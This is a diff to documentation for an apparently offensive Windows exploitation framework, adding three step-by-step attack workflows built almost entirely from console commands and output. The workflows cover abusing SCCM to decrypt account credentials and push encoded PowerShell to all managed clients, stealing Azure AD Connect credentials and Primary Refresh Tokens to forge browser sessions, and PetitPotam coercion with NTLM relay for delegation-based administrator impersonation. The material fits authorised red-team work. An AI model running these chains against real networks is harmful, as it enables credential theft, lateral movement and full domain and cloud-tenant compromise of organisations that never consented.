@@ -652,4 +652,256 @@ winxploit > show hosts -o /tmp/hosts_report.csv --format csv
 
 ---
 
+## Workflow 7: SCCM Attack Chain
+
+*New in v1.1.0*
+
+**Scenario:** The target environment uses System Center Configuration Manager (SCCM/MECM). You want to abuse SCCM to move laterally, extract credentials, and achieve code execution across managed clients.
+
+**Approach:** Enumerate SCCM infrastructure, extract Network Access Account credentials, and leverage SCCM for deployment-based code execution.
+
+### Step 1: Enumerate SCCM Infrastructure
+
+```bash
+winxploit > use ad/sccm/sccm_enum
+winxploit ad(sccm_enum) > set SESSION 1
+winxploit ad(sccm_enum) > run
+
+[*] Enumerating SCCM infrastructure in corp.local...
+
+[+] SCCM Site Information:
+    Site Code:      COR
+    Site Server:    SCCM01.corp.local (10.10.10.30)
+    SMS Provider:   SCCM01.corp.local
+    Version:        5.00.9096.1000 (ConfigMgr 2303)
+
+[+] Distribution Points:
+    - SCCM01.corp.local
+    - DP01.corp.local
+
+[+] Managed Clients: 247
+[+] Client Push: ENABLED
+[+] NAA Configured: Yes
+```
+
+### Step 2: Extract NAA Credentials
+
+```bash
+winxploit > use ad/sccm/sccm_naa
+winxploit ad(sccm_naa) > set SESSION 1
+winxploit ad(sccm_naa) > run
+
+[*] Extracting Network Access Account credentials...
+[*] Querying WMI for SCCM policy secrets...
+[*] Decrypting DPAPI-protected NAA credentials...
+
+[+] NAA Credentials:
+    Username: CORP\sccm_naa
+    Password: SCCM_N@@_2024!
+
+[+] Credential added to store (ID: 15)
+```
+
+### Step 3: Deploy via SCCM
+
+```bash
+winxploit > use ad/sccm/sccm_deploy
+winxploit ad(sccm_deploy) > set SESSION 2
+winxploit ad(sccm_deploy) > set SITE_CODE COR
+winxploit ad(sccm_deploy) > set TARGET_COLLECTION "All Systems"
+winxploit ad(sccm_deploy) > set PAYLOAD_CMD "powershell -enc <base64>"
+winxploit ad(sccm_deploy) > run
+
+[*] Creating SCCM application deployment...
+[*] Targeting collection: All Systems (247 members)
+[*] Deployment created, waiting for client execution...
+[+] Execution confirmed on 12 clients within 60 seconds.
+```
+
+### Step 4: SCCM Takeover (if Full Admin access)
+
+```bash
+winxploit > use ad/sccm/sccm_takeover
+winxploit ad(sccm_takeover) > set SESSION 2
+winxploit ad(sccm_takeover) > set SITE_CODE COR
+winxploit ad(sccm_takeover) > set METHOD admin_role
+winxploit ad(sccm_takeover) > run
+
+[*] Attempting SCCM site takeover via admin role abuse...
+[+] Full Admin role granted to CORP\svc_admin on site COR
+[+] SCCM site takeover complete.
+```
+
+---
+
+## Workflow 8: Azure AD Hybrid Attack Chain
+
+*New in v1.1.0*
+
+**Scenario:** The target has a hybrid Azure AD setup with Azure AD Connect synchronizing on-premises AD to Azure AD. You want to abuse the hybrid configuration to access cloud resources.
+
+**Approach:** Enumerate Azure AD Connect, extract sync credentials, steal Primary Refresh Tokens, and access Azure resources.
+
+### Step 1: Enumerate Azure AD Hybrid Configuration
+
+```bash
+winxploit > use ad/azure/aad_enum
+winxploit ad(aad_enum) > set SESSION 1
+winxploit ad(aad_enum) > run
+
+[*] Enumerating Azure AD hybrid configuration...
+
+[+] Azure AD Connect:
+    Server:         AADC01.corp.local (10.10.10.25)
+    Version:        2.1.20.0
+    Sync Account:   MSOL_4a8b2c1d3e5f
+    Tenant:         corp.onmicrosoft.com
+    Seamless SSO:   ENABLED (AZUREADSSOACC$ computer account)
+    PHS Enabled:    Yes (Password Hash Sync)
+
+[+] Hybrid-Joined Devices: 189
+```
+
+### Step 2: Extract Azure AD Connect Credentials
+
+```bash
+winxploit > use ad/azure/aad_connect
+winxploit ad(aad_connect) > set SESSION 2
+winxploit ad(aad_connect) > run
+
+[*] Extracting Azure AD Connect sync credentials...
+[*] Reading configuration from AADC01 database...
+[*] Decrypting DPAPI-protected credentials...
+
+[+] MSOL Account:
+    Username: MSOL_4a8b2c1d3e5f@corp.onmicrosoft.com
+    Password: Ks#8dj2!mNp@qR4w...
+
+[+] On-Prem AD Sync Account:
+    Username: CORP\MSOL_4a8b2c1d3e5f
+    Password: Same as above
+
+[+] 2 credentials added to store.
+```
+
+### Step 3: Steal Primary Refresh Token
+
+```bash
+winxploit > use ad/azure/prt_theft
+winxploit ad(prt_theft) > set SESSION 2
+winxploit ad(prt_theft) > run
+
+[*] Extracting Primary Refresh Token from hybrid-joined device...
+[*] Accessing CloudAP plugin cache...
+
+[+] PRT Extracted:
+    User: admin@corp.onmicrosoft.com
+    Tenant: corp.onmicrosoft.com
+    Refresh Token: eyJ0eX...
+
+[+] PRT saved to loot/prt_admin.json
+```
+
+### Step 4: Generate PRT Cookie for Browser Access
+
+```bash
+winxploit > use ad/azure/prt_cookie
+winxploit ad(prt_cookie) > set PRT_FILE loot/prt_admin.json
+winxploit ad(prt_cookie) > run
+
+[*] Generating PRT cookie for browser SSO...
+[+] x-ms-RefreshTokenCredential cookie generated.
+[+] Use this cookie in your browser to access:
+    - https://portal.azure.com
+    - https://admin.microsoft.com
+    - https://outlook.office365.com
+
+[*] Cookie value saved to loot/prt_cookie.txt
+```
+
+---
+
+## Workflow 9: NTLM Relay Workflow
+
+*New in v1.1.0*
+
+**Scenario:** You want to coerce NTLM authentication from a target and relay it to a different service for unauthorized access.
+
+**Approach:** Use the relay modules to set up a relay server, coerce authentication, and relay to LDAP/SMB/HTTP targets.
+
+### Step 1: Set Up Hash Capture (Reconnaissance)
+
+```bash
+winxploit > use relay/hash_capture
+winxploit relay(hash_capture) > set LISTENER_HOST 10.10.14.5
+winxploit relay(hash_capture) > set LISTENER_PORT 445
+winxploit relay(hash_capture) > run -j
+
+[*] Starting SMB hash capture listener on 10.10.14.5:445...
+[*] Listening for incoming NTLM authentications...
+[*] Job 1 started in background.
+```
+
+### Step 2: Coerce Authentication
+
+```bash
+# Trigger PetitPotam coercion against the DC
+winxploit > use ad/coercion
+winxploit ad(coercion) > set SESSION 1
+winxploit ad(coercion) > set COERCE_TARGET 10.10.10.10
+winxploit ad(coercion) > set LISTENER 10.10.14.5
+winxploit ad(coercion) > set METHOD petitpotam
+winxploit ad(coercion) > run
+
+[*] Coercing 10.10.10.10 via MS-EFSR (PetitPotam)...
+[+] Authentication coerced! Check relay/hash_capture for captured hash.
+
+# Check captured hash
+winxploit > jobs -v
+[+] Job 1 - relay/hash_capture:
+    Captured: DC01$ - NTLMv2 hash
+    NetNTLMv2: DC01$::CORP:1122334455667788:AABBCCdd...
+```
+
+### Step 3: Full Coerce-and-Relay (Single Command)
+
+For a streamlined attack, use the combined coerce-and-relay module:
+
+```bash
+winxploit > use relay/coerce_and_relay
+winxploit relay(coerce_and_relay) > set SESSION 1
+winxploit relay(coerce_and_relay) > set LISTENER_HOST 10.10.14.5
+winxploit relay(coerce_and_relay) > set COERCE_TARGET 10.10.10.10
+winxploit relay(coerce_and_relay) > set COERCE_METHOD petitpotam
+winxploit relay(coerce_and_relay) > set RELAY_TARGET ldaps://10.10.10.10
+winxploit relay(coerce_and_relay) > set RELAY_ATTACK rbcd
+winxploit relay(coerce_and_relay) > run
+
+[*] Starting NTLM relay server on 10.10.14.5...
+[*] Relay target: ldaps://10.10.10.10
+[*] Attack type: RBCD delegation
+[*] Coercing 10.10.10.10 via PetitPotam (MS-EFSR)...
+[+] Incoming auth from DC01$ (10.10.10.10)
+[*] Relaying to ldaps://10.10.10.10...
+[+] RBCD delegation configured: ATTACKPC$ -> DC01$
+[+] Use S4U2Proxy to obtain service ticket as any user.
+```
+
+### Step 4: Leverage Delegated Access
+
+```bash
+# Use the RBCD delegation to get a service ticket
+winxploit > use ad/delegation/rbcd
+winxploit ad(rbcd) > set SESSION 1
+winxploit ad(rbcd) > set TARGET DC01
+winxploit ad(rbcd) > set IMPERSONATE administrator
+winxploit ad(rbcd) > run
+
+[*] Performing S4U2Self + S4U2Proxy...
+[+] Service ticket obtained for CORP\administrator -> cifs/DC01.corp.local
+[+] Credential added to store (ID: 20)
+```
+
+---
+
 [Back to Home](./) | [Previous: OPSEC Engine](opsec) | [Next: REST API](api)
